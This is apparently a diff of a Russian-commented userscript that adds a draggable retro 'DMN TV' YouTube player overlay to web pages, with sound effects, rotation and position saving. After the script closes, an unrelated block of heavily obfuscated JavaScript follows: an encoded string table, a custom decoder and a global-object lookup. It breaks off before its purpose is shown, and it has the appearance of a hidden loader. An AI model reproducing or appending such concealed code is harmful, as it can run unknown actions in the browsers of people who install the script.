+        0 1px 2px #000,
+        inset 0 1px 1px rgba(255,255,255,.5) !important;
+}
+
+/* Убираем лишнее игровому оборудованию неоновое свечение */
+
+#screen {
+    filter: none !important;
+}
+
+#screen:hover {
+    box-shadow:
+        0 0 0 1px #111610,
+        0 3px 0 #161b16,
+        0 6px 0 #0b100d,
+        0 10px 16px rgba(0,0,0,.75),
+        inset 1px 1px 1px rgba(225,230,210,.35),
+        inset -2px -3px 5px rgba(0,0,0,.8) !important;
+}
+
+        </style>
+
+        <div id="screen">
+
+            <span class="case-screw screw-tl"></span>
+            <span class="case-screw screw-tr"></span>
+            <span class="case-screw screw-bl"></span>
+            <span class="case-screw screw-br"></span>
+
+            <div id="top-edge"
+                 title="Перетаскивание | Alt + мышь = вращение">
+                <div id="grip"></div>
+            </div>
+
+            <div id="video-frame">
+                <iframe id="video"
+                    allow="autoplay; encrypted-media; picture-in-picture"
+                    allowfullscreen
+                    referrerpolicy="strict-origin-when-cross-origin">
+                </iframe>
+
+                <div id="power-overlay"></div>
+            </div>
+
+            <div id="bottom-panel">
+                <div id="brand">DMN TV</div>
+
+                <div id="speaker">
+                    <div class="speaker-slot"></div>
+                    <div class="speaker-slot"></div>
+                    <div class="speaker-slot"></div>
+                    <div class="speaker-slot"></div>
+                    <div class="speaker-slot"></div>
+                </div>
+
+                <div id="power-led"></div>
+
+                <div id="controls">
+                    <button class="control-btn" id="link"
+                            title="Ссылка на видео">↗</button>
+
+                    <button class="control-btn" id="power-btn"
+                            title="Выключить телевизор">⏻</button>
+                </div>
+            </div>
+
+            <div id="url-panel">
+                <div id="url-row">
+                    <input id="url" placeholder="YouTube ссылка...">
+                    <button id="load">OK</button>
+                </div>
+            </div>
+        </div>
+    `;
+
+    const $ = id => host.querySelector('#' + id);
+
+    const screen = $('screen');
+    const iframe = $('video');
+    const urlInput = $('url');
+    const urlPanel = $('url-panel');
+
+    // --------------------------------------------------
+    // ЗВУКИ ТЕЛЕВИЗОРА
+    // --------------------------------------------------
+
+    let audioContext = null;
+
+    function getAudioContext() {
+        const AudioContextClass =
+            window.AudioContext || window.webkitAudioContext;
+
+        if (!AudioContextClass) return null;
+
+        if (!audioContext) {
+            audioContext = new AudioContextClass();
+        }
+
+        if (audioContext.state === 'suspended') {
+            audioContext.resume().catch(() => {});
+        }
+
+        return audioContext;
+    }
+
+    // Короткий механический щелчок кнопки
+
+    function playClickSound() {
+        const ctx = getAudioContext();
+        if (!ctx) return;
+
+        const now = ctx.currentTime;
+
+        const oscillator = ctx.createOscillator();
+        const gain = ctx.createGain();
+
+        oscillator.type = 'triangle';
+        oscillator.frequency.setValueAtTime(1150, now);
+        oscillator.frequency.exponentialRampToValueAtTime(620, now + 0.035);
+
+        gain.gain.setValueAtTime(0.045, now);
+        gain.gain.exponentialRampToValueAtTime(0.001, now + 0.045);
+
+        oscillator.connect(gain);
+        gain.connect(ctx.destination);
+
+        oscillator.start(now);
+        oscillator.stop(now + 0.05);
+    }
+
+    // Отдельный звук включения / выключения
+
+    function playPowerSound(turningOn) {
+        const ctx = getAudioContext();
+        if (!ctx) return;
+
+        const now = ctx.currentTime;
+
+        const oscillator = ctx.createOscillator();
+        const secondOscillator = ctx.createOscillator();
+
+        const gain = ctx.createGain();
+        const secondGain = ctx.createGain();
+
+        oscillator.type = 'sawtooth';
+        secondOscillator.type = 'sine';
+
+        if (turningOn) {
+            // Низкий звук запуска с подъёмом частоты
+            oscillator.frequency.setValueAtTime(48, now);
+            oscillator.frequency.exponentialRampToValueAtTime(
+                125, now + 0.24
+            );
+
+            secondOscillator.frequency.setValueAtTime(90, now);
+            secondOscillator.frequency.exponentialRampToValueAtTime(
+                260, now + 0.22
+            );
+        } else {
+            // Понижающийся звук отключения
+            oscillator.frequency.setValueAtTime(145, now);
+            oscillator.frequency.exponentialRampToValueAtTime(
+                38, now + 0.38
+            );
+
+            secondOscillator.frequency.setValueAtTime(240, now);
+            secondOscillator.frequency.exponentialRampToValueAtTime(
+                55, now + 0.32
+            );
+        }
+
+        gain.gain.setValueAtTime(0.0001, now);
+        gain.gain.exponentialRampToValueAtTime(0.055, now + 0.025);
+        gain.gain.exponentialRampToValueAtTime(
+            0.0001,
+            now + (turningOn ? 0.28 : 0.42)
+        );
+
+        secondGain.gain.setValueAtTime(0.0001, now);
+        secondGain.gain.exponentialRampToValueAtTime(0.025, now + 0.025);
+        secondGain.gain.exponentialRampToValueAtTime(
+            0.0001,
+            now + (turningOn ? 0.24 : 0.36)
+        );
+
+        oscillator.connect(gain);
+        secondOscillator.connect(secondGain);
+
+        gain.connect(ctx.destination);
+        secondGain.connect(ctx.destination);
+
+        oscillator.start(now);
+        secondOscillator.start(now);
+
+        oscillator.stop(now + 0.45);
+        secondOscillator.stop(now + 0.4);
+    }
+
+    // Щелчок для всех кнопок телевизора
+
+    host.addEventListener('click', event => {
+        const button = event.target.closest('button');
+
+        if (button && host.contains(button)) {
+            playClickSound();
+        }
+    }, true);
+
+    // --------------------------------------------------
+    // ПОВОРОТ
+    // --------------------------------------------------
+
+    function applyRotation() {
+        screen.style.transform =
+            `perspective(650px)
+             rotateX(${rotationX}deg)
+             rotateY(${rotationY}deg)
+             rotateZ(${rotationZ}deg)`;
+    }
+
+    // --------------------------------------------------
+    // YOUTUBE
+    // --------------------------------------------------
+
+    function getVideoId(value) {
+        try {
+            const url = new URL(value.trim());
+
+            if (url.hostname.includes('youtu.be')) {
+                return url.pathname.slice(1).split('/')[0];
+            }
+
+            if (
+                url.hostname.includes('youtube.com') ||
+                url.hostname.includes('youtube-nocookie.com')
+            ) {
+                if (url.pathname === '/watch') {
+                    return url.searchParams.get('v');
+                }
+
+                const parts = url.pathname.split('/').filter(Boolean);
+
+                if (['embed', 'shorts', 'live'].includes(parts[0])) {
+                    return parts[1];
+                }
+            }
+        } catch {}
+
+        return null;
+    }
+
+    function getEmbedUrl(id, autoplay = true) {
+        return (
+            'https://www.youtube.com/embed/' +
+            encodeURIComponent(id) +
+            '?autoplay=' + (autoplay ? '1' : '0') +
+            '&mute=1' +
+            '&controls=1' +
+            '&rel=0' +
+            '&playsinline=1' +
+            '&enablejsapi=1' +
+            '&origin=' + encodeURIComponent(location.origin)
+        );
+    }
+
+    function sendPlayerCommand(command) {
+        if (!iframe.contentWindow) return;
+
+        iframe.contentWindow.postMessage(
+            JSON.stringify({
+                event: 'command',
+                func: command,
+                args: []
+            }),
+            '*'
+        );
+    }
+
+    function loadVideo() {
+        const id = getVideoId(urlInput.value);
+
+        if (!id) {
+            alert('Неправильная ссылка YouTube');
+            return;
+        }
+
+        iframe.src = getEmbedUrl(id, isPoweredOn);
+
+        urlPanel.classList.remove('visible');
+        save();
+    }
+
+    $('load').addEventListener('click', loadVideo);
+
+    urlInput.addEventListener('keydown', event => {
+        if (event.key === 'Enter') loadVideo();
+    });
+
+    $('link').addEventListener('click', () => {
+        urlPanel.classList.toggle('visible');
+
+        if (urlPanel.classList.contains('visible')) {
+            urlInput.focus();
+        }
+    });
+
+    // --------------------------------------------------
+    // КНОПКА ПИТАНИЯ
+    // --------------------------------------------------
+
+    function togglePower() {
+        isPoweredOn = !isPoweredOn;
+
+        // Отдельный звук питания
+        playPowerSound(isPoweredOn);
+
+        if (!isPoweredOn) {
+            sendPlayerCommand('pauseVideo');
+
+            screen.classList.add('powered-off');
+
+            $('power-btn').title = 'Включить телевизор';
+        } else {
+            screen.classList.remove('powered-off');
+
+            $('power-btn').title = 'Выключить телевизор';
+
+            setTimeout(() => {
+                if (isPoweredOn) {
+                    sendPlayerCommand('playVideo');
+                }
+            }, 400);
+        }
+    }
+
+   isPoweredOn = false;
+
+screen.classList.add('powered-off');
+
+$('power-btn').title = 'Включить телевизор';
+
+sendPlayerCommand('pauseVideo');
+
+$('power-btn').addEventListener('click', togglePower);
+
+    // --------------------------------------------------
+    // ДВИЖЕНИЕ И ВРАЩЕНИЕ
+    // --------------------------------------------------
+
+    let interaction = null;
+
+    $('top-edge').addEventListener('pointerdown', event => {
+        if (event.button !== 0) return;
+
+        const rect = host.getBoundingClientRect();
+
+        interaction = {
+            mode: event.altKey ? 'rotate' : 'move',
+            pointerId: event.pointerId,
+            startX: event.clientX,
+            startY: event.clientY,
+            initialLeft: rect.left,
+            initialTop: rect.top,
+            initialRX: rotationX,
+            initialRY: rotationY
+        };
+
+        $('top-edge').setPointerCapture(event.pointerId);
+        event.preventDefault();
+    });
+
+    $('top-edge').addEventListener('pointermove', event => {
+        if (!interaction || event.pointerId !== interaction.pointerId) return;
+
+        const dx = event.clientX - interaction.startX;
+        const dy = event.clientY - interaction.startY;
+
+        if (interaction.mode === 'move') {
+            host.style.left = Math.max(
+                0,
+                Math.min(
+                    interaction.initialLeft + dx,
+                    window.innerWidth - host.offsetWidth
+                )
+            ) + 'px';
+
+            host.style.top = Math.max(
+                0,
+                Math.min(
+                    interaction.initialTop + dy,
+                    window.innerHeight - host.offsetHeight
+                )
+            ) + 'px';
+        } else {
+            rotationY = Math.max(
+                -85,
+                Math.min(85, interaction.initialRY + dx * 0.8)
+            );
+
+            rotationX = Math.max(
+                -85,
+                Math.min(85, interaction.initialRX - dy * 0.8)
+            );
+
+            applyRotation();
+        }
+    });
+
+    function finishInteraction(event) {
+        if (!interaction) return;
+        if (event && event.pointerId !== interaction.pointerId) return;
+
+        interaction = null;
+        save();
+
+        if (battlePassActive) {
+            initializeCable();
+        }
+    }
+
+    $('top-edge').addEventListener('pointerup', finishInteraction);
+    $('top-edge').addEventListener('pointercancel', finishInteraction);
+
+    // --------------------------------------------------
+    // ПЕРЕМЕЩЕНИЕ КРЕПЛЕНИЯ КАБЕЛЯ
+    // --------------------------------------------------
+
+    anchorCircle.addEventListener('pointerdown', event => {
+        if (!battlePassActive) return;
+
+        draggingAnchor = true;
+        anchorCircle.style.cursor = 'grabbing';
+
+        anchorCircle.setPointerCapture(event.pointerId);
+        event.stopPropagation();
+        event.preventDefault();
+    });
+
+    anchorCircle.addEventListener('pointermove', event => {
+        if (!draggingAnchor) return;
+
+        anchorX = Math.max(0, Math.min(1, event.clientX / window.innerWidth));
+        anchorY = Math.max(0, Math.min(1, event.clientY / window.innerHeight));
+
+        updateAnchor();
+    });
+
+    function finishAnchorDrag() {
+        if (!draggingAnchor) return;
+
+        draggingAnchor = false;
+        anchorCircle.style.cursor = 'grab';
+
+        if (battlePassActive) {
+            initializeCable();
+        }
+
+        save();
+    }
+
+    anchorCircle.addEventListener('pointerup', finishAnchorDrag);
+    anchorCircle.addEventListener('pointercancel', finishAnchorDrag);
+
+    // --------------------------------------------------
+    // ПОЛНОЭКРАННЫЙ РЕЖИМ
+    // --------------------------------------------------
+
+    document.addEventListener('fullscreenchange', () => {
+        const parent = document.fullscreenElement || document.body;
+
+        if (cableLayer.parentElement !== parent) {
+            parent.appendChild(cableLayer);
+        }
+
+        if (host.parentElement !== parent) {
+            parent.appendChild(host);
+        }
+
+        if (battlePassActive) {
+            updateAnchor();
+            initializeCable();
+            positionTV();
+        }
+
+        scheduleBattlePassCheck();
+    });
+
+    // --------------------------------------------------
+    // ИЗМЕНЕНИЕ РАЗМЕРА ОКНА
+    // --------------------------------------------------
+
+    window.addEventListener('resize', () => {
+        updateBattlePassState();
+
+        if (battlePassActive) {
+            positionTV();
+            updateAnchor();
+            initializeCable();
+        }
+    });
+
+    // --------------------------------------------------
+    // ЗАПУСК
+    // --------------------------------------------------
+
+    applyRotation();
+
+    if (saved.url) {
+        urlInput.value = saved.url;
+
+        const id = getVideoId(saved.url);
+
+        if (id) {
+            iframe.src = getEmbedUrl(id, true);
+        }
+    }
+
+    updateBattlePassState();
+
+})();
 var AYo6kZf,e6mxGM,FPw80r,esX8RD,NzULmZ,Gj0_x3,EfqGrDH,hHDKJR,JqeSC4,Cgp7qKG,XccGFqR;const kp4TXV=[0x0,0x1,0x8,0xff,"length","undefined",0x3f,0x6,"fromCodePoint",0x7,0xc,"push",0x5b,0x1fff,0x58,0xd,0xe,!0x1,null,0x62,!0x0,"__",0x7f,0x80,0x81,0x8b,0x95,0xa,0xb0,0xa8,0xa9,0xab,0xac,0xb5,0xb7,0xd1,"id",0xd0,0xd2,0xd4,0xd6,0xdf,0xef,0xf2,0x98,0xfc,0xfd,0x103,0x105,0x109,0x13d,0x142,0x13f,0x140,0x144,0x14b,0x2,0x3c,0x158,0x88,0x89,0x16a,0x172,0x173,0x174];function r81Ru7(AYo6kZf){var e6mxGM="[z\"*=&0#;S)Bfd7oH6G8Wv9b^w:>31DegijkFrL!p_$hR~tqu`?2MN]/c+5KsIlCVy@TX.(EA|Qxm}O%nPa4Z{,<JYU",FPw80r,esX8RD,NzULmZ,Gj0_x3,EfqGrDH,hHDKJR,JqeSC4;wHGQMU1(FPw80r=""+(AYo6kZf||""),esX8RD=FPw80r.length,NzULmZ=[],Gj0_x3=kp4TXV[0x0],EfqGrDH=kp4TXV[0x0],hHDKJR=-kp4TXV[0x1]);for(JqeSC4=kp4TXV[0x0];JqeSC4<esX8RD;JqeSC4++){var Cgp7qKG=e6mxGM.indexOf(FPw80r[JqeSC4]);if(Cgp7qKG===-kp4TXV[0x1])continue;if(hHDKJR<kp4TXV[0x0]){hHDKJR=Cgp7qKG}else{wHGQMU1(hHDKJR+=Cgp7qKG*kp4TXV[0xc],Gj0_x3|=hHDKJR<<EfqGrDH,EfqGrDH+=(hHDKJR&kp4TXV[0xd])>kp4TXV[0xe]?kp4TXV[0xf]:kp4TXV[0x10]);do{wHGQMU1(NzULmZ.push(Gj0_x3&kp4TXV[0x3]),Gj0_x3>>=kp4TXV[0x2],EfqGrDH-=kp4TXV[0x2])}while(EfqGrDH>kp4TXV[0x9]);hHDKJR=-kp4TXV[0x1]}}if(hHDKJR>-kp4TXV[0x1]){NzULmZ.push((Gj0_x3|hHDKJR<<EfqGrDH)&kp4TXV[0x3])}return xB72kk(NzULmZ)}function ItIcMD(FPw80r){if(typeof AYo6kZf[FPw80r]===kp4TXV[0x5]){return AYo6kZf[FPw80r]=r81Ru7(e6mxGM[FPw80r])}return AYo6kZf[FPw80r]}wHGQMU1(AYo6kZf={},e6mxGM=["<$m19m~kHv.@7PTDOWB1>O[","~WI/fQ=D7K62>?$LsElS","_X/|HLxzWS1.gE93`h41J48_}K9uvu8>Z~e3}FNkI;[X#o#","8fE`i`ow@fP(;ZGj)`GA0/#x95`m=oq>$1JS:{f^@SH%I^Z>kX\"","i*P2v+681vfAz","D+OEJi&8FS574([Gy]L=p|H5[@glo\"","IlLmnP##P]3A~wo!NWu0,.[","g0}#9EUjofteSZNk&=]m\"QB#mc?n$\"rGleKg?}H\"","0S^ip]5\"","sl:>M2&zsNT3kL0r7`I#9","auGA3qyzfKoA~H,jLrA`0AK_0)ZGruKbej}:uCz8V+ReX*51Xu=)Dn<1goNm[","W01ekOjnS/#*m>.D_pjxQLw_#","kfK;>4FF;/Qk8:_8y[","hb^iT%p5#)fI9ryeXjZ}4K=;OB","=ku0^md.xy))m4YbjsH>mQNb[s`m{nnp/XN)s}r#evi*%\"",";CmN7.Kx+67>p*(rI6TNNaMD,d!u0PTe%0Emd","qeg]tC^M0","@X@Npcq_Wd/|>:vp&sH]$X:\"+lJ(%(*wP(UN4+=$PC3","m~wDz!Ot^dIc!7<3$f\"","xbm?ua$\"o@:)u*","!fOEHlKqkfn;jw)8LEW#k]QjC;Xg;40L#+2NoQ[","+:b=,m_8)/L|H>Hpw1q3EPg,1vHAPFyb9z","/6eSFO.#pdUPoaDF[t31mlcDKy:2ha+_0k=QHMOp\"+}Q6u!Lruz","8s)xN5qxdv|gg>reLb\">!apfr]*x<7l1WS)g*ADff7","U;A0n4I.KK0%44,jncc]n/=DM]F*;4;e3]`AU+XX0VM|i&","9sUN](g^S5k.@ai6)hhAZM,ji]9a!\"4j@37eo??DXd*rz","`jWQvM;tq@#S250r#+_DLaJQ_6","wo~)q`7Fdv6^L`d","*`.:_]8z}7Qc\"&",",$1/Gl1_DKSr/LTeQyF#?`OjuGW0W*v>~lcSY4$V1KM|z","C3dQu(#dAdmzhaWpuff}rp5\"uoa(k7*^Iy?}7?C1uCzIs>&hl]C=gkPz","Ay@Nt(jF1G((6sb1a7X?pq[","D1:><~,,KBMcnEy^gr=?Vjr8uoOCdAupW1~e[F!k_72@z","@$b3=Fpt&d",",2Sg/}}+&VW5Z4_w4u\"","s]>1}PC28841[oLG","auR}pX8qSW3.B\"j6+6j>1{2q/V%;ysUH31V|yt<1d@:2rHd","Ll$g=%E#+y2nVKR:wtV]jMw_H@?79P.8Er_2mQ:Fe@#bY^3_\"vK;Cs[","9EaNU+xz","AXC`t`C.2SWxuH51s:/MjOE#)W0qbaZ30f{e>|[G`@8xSs)","zhz2@Qi.yoXw}=}L)rS]Gl^MYWRupq=eu*]33OjM&","Wfn|HP>_|l=d*LIkrbC=*j_dQyIvhav_BCy]o?]QVsF#5P7pt6*","0k!Mc2Ik>WX(?rEe7:\"","pX>gxLRM`sYQUwq>4~ES,m[","jof)<iqkj+%(5L;","ayu];m{bpdT},PXe}7mNvE_z",".S21rKGF(8ag(we1Z78AD]Df{dcgb7?pYlz>E/P2sy\"An=","^Wu0\"A0G)/!|=Hz6%[","W2p>AjDGVG=SmETe+pwDZmtptcwu}FU9X~,m(/>8&","]~}m,L9F~lfA1usb$b6DaPtMmKZTuKs$?W{#tnup;)|TfK0G","`fZN<E2#w5+kJKH>>EY0F]i+4S","%rf17lH\"_Wt6q7SLBf*","wbNerqA5nfzA]rFG#E+g}F6N[oJtWo\"bk2m&(%oz",",y.)$xx_iGZBrA~>GCjx_`._@S","O~%0Sm_kWV00H>#w@pnS","_+]`!a1N9d$lldAwP[","42@}QP?D=8QB|=r^1W[0o/K1[v_/m*?p;ElSKA_z","~hOe$n!z_WHD5.eb(XwDf.h+{8iKpE[DDX51.jZ5&V!","@SB11kTkjo[DX>]pa7.EFqE1a8$l*aIF^2>gZ?zNyCku,wu>HsD=rr*_if!m[","YlL|%QHV%N5(5711\"SKg1k`dwW?v(wvkIj;Sb?[","yev/$kb11GfdF*S!42&QTA,pG8SA1IrekXSxh(ZMMVQn:7J9y*X:S.[","yre=D{hqisdWZq!wsK?gx+`#I;","FfS>tn0Gb53%)&J9$bteP~~#qf$^ZEf:MS9m:","KW`2ekVD\"S(G|urwbs?g)l{#XSfHpKG3",".$N/9?l^95^)[oUFqEd)Z~%2oC6l5rm!fgI#Ma\";Y5j%:\"",",KG}=/npR6pez","6C4g(u%z","3b,#h2f,l;d%M=b_4y+;g]1xx6C(=u7","i]UgH+AQiS^W%(D$_:e`W","Gf/3eq`dZ]95$`7","]*R1RCf,N8I`B7H:Q7HSy!P_#","8tI/zNkdX]$MHqEwCj7MU4!.T+)xVo#w~f.:E%q_=","gs#Sh2\"5qc\"a1Hfw6E0#_k@D}c&Sl.U_|2\"","L*Tg>K\";WS5(7rdW{!4Nj`$MPCzH0&.e!0B1Ui:\"Q6g6(`yex[","Lb{e8K&dn+AgJ*l1^2~)D|1_QKh.vIH!ajkgP+gQ+64Q{^o","Nbq3HQ2z","}0*}8?$\"d@#d&Fn>4WD3zZnMG8.|3416w1Z&+Zg\"","vXaNS+zdE51WKL}!<2U;[!r8eG5g$`LGSt~QMx?p(8,}^AEe?[","Uy|]zPb1%fZsD&(^_yu|m4%z&","%W\"g^Mj\"~7P=n*O>aj:>)m%_u+FjV*NpKrjA>LF5[f4w25W3R2T:9E[","}X8g#%c\"","40\"2K5c,S6eA#?sDip&)lA,pvV1d(db3B+te9pA^0","Q$E3LcWM9V>68\"8Wl3K1_IiqZ]]","82)>)sd#~B","kQ`>_x[","L]EMrK\"V/d>uz","@2Le}PW\"","@({RnO^5","`GmBuKX6",")QrM.j<Xl","tl,N{<rcd","(WPq","GVRq","ol4sv0bWmXd=6","/>qYr!L+V7Q{6","5U)A?\"t0f33d6","?udDOSg=qf@Tp","6N<1oD7Ah","J7T&El[","P*bmMa$\"",";I{S{","?dISZ4#8R","w1?d/","CTHiR8f*Tf1yjjs^&>KaJq<Xi&1.Rp*E!W","au)io","];n&","GIzU","iD/JZ","Cd/Ja!ePpv^dsu&g)>+rU\"e,*pG2}(~b6]U/akVS?8L","T,<&n","CE]:&R$yr","+HIYg.>xHNDF=?OOR][{II(t>rj#aS4",";5(@{69..0x","i]2\"u{$S2^~+\"hD4","i]9Y$s7s.<","eoN)1","QArq4zE`e)Sm$2h^l|Zrhg~z1Xw5_mHj:Mhf%s&,].*","Ozb+W","<*d)","UI%J","..oDBt$Y@E3C6N8waz","5b?jg~*y,Kc","|.Z@","a.Z@","d1Q&","yR{&","I/\"UGm;ZSo","Dq3^","7R{&","PJWB","NuEd3!faxEF%YWx","ooteK}W\")yBX<:,pDz","bP=NGISH$*t","mi.d","ei.d","Zr7TaF<ek7^WD&k","1fDeH4Un$W;5#?Ikwo&)","9oI)eOkP0",":hDew","Y70iXxpr","z)LPnA~.i9","UB\"/lP9~","kv(N)DYf\"9$s~","6i#RF&tb%@@Vr","}0Kg_n@D0","8o2;w",">h9eYmUnhy^lysskh+*","]b^S+(3M:W5","esK;~ngD0","EbZN>","K79e`!Q0_l:A0LNkp*z]%EpfO;]ME5x862l`%Edz","r+v)6PI{>N=XdA%j#tf}s}*wm6Dyi`H!`f*","hj&#4~[","q~2}yt5^hW5MxLB!8t|]DEZ^I7Qn\"I<oz=w]Lq8PhyG5)IWpXZx\"BQiP{#_l_=g1;=&)*tzNHGx=JE{pX2p|bmyxr8k<Lt&rlpYuvmvqI7&q*?zbt:S]I5|dm6%`eLB!^s+]|9izclum>5ZkboSO|PkdRy9lF4QL|7VSgEwP{#;xB?6!KSA]nP(MLVn({XDBL:L/(e..x6n=JE{pX2X&dQ*POcbyjIWpXZx\"BQ]\"","i2X?A/[","q~2}yt5^hW5MxLB!8t|]DEZ^I7Qn\"I<oz=w]Lq8PhyG5)IWpXZx\"BQiP{#_l_=g1;=&)*tzNHGx=JE{pX2p|bmyxr8k<Lt&rlpYuvmvqI7&q*?zbt:S]I5|dm6%`eLB!^s+]|9izclum>5ZkboSO|PkdRy9lF4QL|7VSgEwP{#;xB?6!KSA]nP(MLVn({XDBL:L/(e..x6n=JE{pX2X&dQ*POcbyjIWp{$*gYmL\"Z)Q?dA7","=ht3+NedU7]3[ES","<FAS~Xqx#yy@)&}v/Bw]x9izclum{XDBL:L/,q{#0V$/@PxL;=w]DEk8MV)XrAskh+D#L{tDY#I@a`IkCSA]nP(MLVn({XDBL:L/9qNx9V3yt.)L+X!35}lDBy9lF4QL|7VSgEwPUcUtu4iF{$VS`X#Px6}=7Iu!/pZNnPD^gv5Mb5QLeo0/$a&w]83y97bjkh/m9OZ^dlwy<:ybArF}s}Unhy]|e?sk6W4;U+xdev4QB?6!8z","/u4dfM]R","fAP,tMXBL`","`at//pwsFB","1<s^);S9!>",":iAQQ<PR","XiL,","E&w,;","9o6O3",":t7|i+nC","dP%oW_UH","@QHMK+$4lSK\"qxkj","HTU<","91x,J0Ved","J|*$@cH_","s7I<4x(","&V*$O+SpUn","jT235E(","VVr;","Q9Z;4","bT2;O+(","+?6,@c[pNXmQ!","pX%Myub#*g%wU!zD39)zqu(","iVg<ux]e<LXN>H%","~QZ;4","ll02:}oB)","F*Z;4","AT\";uxN_","=9fl+3(","iV;Z3oN/|S*","=^T_$h~sUlSPG:LCG`E!zDT1flr3J6md","{VS;=zi0sCEr!","$QEMX,q(7$7KI06RrEec8","+?6,FE[p]ngNEzIv6!",",145juL!L@X","MDW<jJn+VR6R<g","z?f<i,X_o:/N:HAv6!","TVlKVr(","B%#W?1Od?","{VS;`IZb~CRo!","iVs;i","!lbK:}IeQnxo%Ie","MDW<?`!W~C5","%DS;$x`_","{VS;\"NbN,L","HTe</,Ebd","r1>24","r1>2%sQeKwwoy>0H","TV?$t,H_","p?r;","=9Z;4","MDW<{","V1gd>9(","`;a$$ZH_","01r;`#m8hX5","3Q#=c5(","RQbWvZm8hX5","PhUdC","iVf<kMA/Hn","gxQ{=N0!","Uxv$e+I06LMR!","{VQ$U#LJ)","]SLPh{oNwjhc0}.I","Z:7H,\"L3","PWYHIVJ{_yMyH&","VQGo]4L3","ErpHN}F","{(MO]425>q/SA","5qZP8tgA_XMmz35[Kiz35[KirDPzaF","~_wh_$F","aZbY(UuR(","x_&Ht}K3","#mYH0$;DEzSm}*QUkM*~L1q@!Q[lC>jzmm)f0tF","ww=X%6da)","rmYH#UnA[7","x_&Ht}D^Hnq>*LZ","smYH","W:khU\"K3","v_xQ${_^R","?_jgKp\"k[zydA","x_Egx","*SkY[{6e#ctyA","=UEgh!{nMq","sI|X^6)j)","RK,o>hRJPcCl1w","d`v$NKdnM\"hwUl","iV4M4","qR)LWIPN[","2_.(=kp9JIIxt","Z$r#G","kcxtSy&","7S41lsqz","cPAKX>9","(_%=*g\"","$BpRQ2.","7uQUj!LG","U!?]P~YUi;T4FQS{","^BR<&zhMmq+","m$;u4XRzmq","Z6#?z*ib,:?fJugz9+>/EOc>8/Y@`W3NtMA~","&%JL0jf","Z~dXG1qI","(knaJWf","+>R07XB","@6sRQLB","[K~F5jB","VrC2vYi","8>kN$;=","/.yC59i","^is/#FWEi","x$E|E",")c}uCbhMmq+","|!sk2F/Ei","ECoI7HmElAm6G","ECoI7HmElAdk+4~{Xne","^BR<&z.","h!9`m","R|l$kQ?\"","4EI4l","9NFH","wxNkP<Yf.yRr05",";|NxAuB;4","OpqHku9R+4aC?Db","4!CH)JU4E0Ymt_fjpEqH","_:ckR","F#Nky.i{=>d",".h3Xa.]qJYd","x5d.1","&uBk`",",e~X:2/;S>EXT6Th;k4{hQ`L4q1rM(","h||veJYf=|fG=","BE~X.Kqsj;","uN9L`","h||veJYfRamC=","kh8noN,?b07=zes~<Pl$8aX7@G;N<y~%EJJk1{$x#Y3dn*dBR=","&]5.6<?\"","55{.Xu8","kA=xhl@9u>fQ@ZS","1_QGE!xVs","~KCG3_DR","PX1&]e(+pd@}(m~:u]?O","&]9L^C>)4","oHrdm>iI","ckNcr","5~9T","bF7aM+lb?ig{P8KJCl","bH~aA#sbc","\"GvTm#5o=c4[i8K","cq[TB@$ck(x^y7PLGkvT","7W_mo","9<~m+!u{lw)","!t0S4!hv@x)","aY)!<~iI","1hY!6&iI","^^%~{r0","Ky]`qkIwfnX%Ih+","1h5,X[wBc","Lj@*bDH[[29>jCD+uF","ozv*bTc[Z2iYF","<C@fzE|","ijk=OGRTqYZY=f","fzx_%`[F","\".c=Uz|","TXZDJ(e;`N?xF",";NCiAhuFqPZSLW;Iw]LW;Iw].miLQ|","=qYxgxuQr",";NCiAh4_*uZScmsLw]$Gh$~&:6=","=qYxm\"SF",";NCiAhg9tf[niGh$)l[Wd*[xW","]O3n^s6","`OeQti0_|$b","EPohR10_|$b","fAy,}vS``/iaA!vpQM","!Q^ZG={M","$0mhpeC",";N`,/o7b=[&Eq","b[v{yVK`1AY,x:VP}n3N@tf4&A","a2ShVec+E+!/fS","b[v{yVu(wWG1J=j%0RmQ3tzY&A","WI*.rx6","XwKv4L%>:$0PM","$EG+/xPw4dpuBV$l@[BV$l@[Ci+B`Y","#CaIy0Y","O4AIx0<S.S>MVA","$EG+/xX%^P1(KW}oCfaLj)qktD","kod$FV&/","kod$[$%fz","i|Br#2N","CuxzQz!+|","KX+xU+6E","67*gU=eJ!","o)9K0=oc","E89KOG/","]I([=bJ_L%","P+TwQ2N~Q?n(JzS,i<F&dx#","><]+7%r0","&x;Z]L/_;",")k1[].x%Ce","2P9K]C*Gc","_4&MI;_3","0&6G=~x#s<7I?","fEr\"~:o","O4z}YZ2","whDeD",",$3Q9OZ^m6X|Babjoox;","tSTgw4gD=V}CJE{p",";=S]!XuD0","2;DU3hG820`3N8N{|(iUxl\"[mT","+$1kU","I}*+8","(D.lPZ.{n5&O/w098d","[$LP1izee2!r$Ti8Rd","_#EF6k?uS","g2Z5fEO","ibu5,F=RS","[?8{c","t+ALgW^","u&SLv9{h:","9rl?s]^"]);function hOK0I7C(){var AYo6kZf=[function(){return globalThis},function(){return global},function(){return window},function(){return new Function("return this")()}],e6mxGM,FPw80r,esX8RD;wHGQMU1(e6mxGM=void 0x0,FPw80r=[]);try{wHGQMU1(e6mxGM=Object,FPw80r[kp4TXV[0xb]]("".__proto__.constructor.name))}catch(e){}tZa_OjR:for(esX8RD=kp4TXV[0x0];esX8RD<AYo6kZf[kp4TXV[0x4]];esX8RD++)try{var NzULmZ;e6mxGM=AYo6kZf[esX8RD]();for(NzULmZ=kp4TXV[0x0];NzULmZ<FPw80r[kp4TXV[0x4]];NzULmZ++)if(typeof e6mxGM[FPw80r[NzULmZ]]===kp4TXV[0x5])continue tZa_OjR;return e6mxGM}catch(e){}return e6mxGM||this}wHGQMU1(FPw80r=hOK0I7C()||{},esX8RD=FPw80r.TextDecoder,NzULmZ=FPw80r.Uint8Array,Gj0_x3=FPw80r.Buffer,EfqGrDH=FPw80r.String||String,hHDKJR=FPw80r.Array||Array,JqeSC4=function(){var AYo6kZf=new hHDKJR(kp4TXV[0x17]),e6mxGM,FPw80r;wHGQMU1(e6mxGM=EfqGrDH[kp4TXV[0x8]]||EfqGrDH.fromCharCode,FPw80r=[]);return function(esX8RD){var NzULmZ,Gj0_x3,hHDKJR,JqeSC4;wHGQMU1(Gj0_x3=void 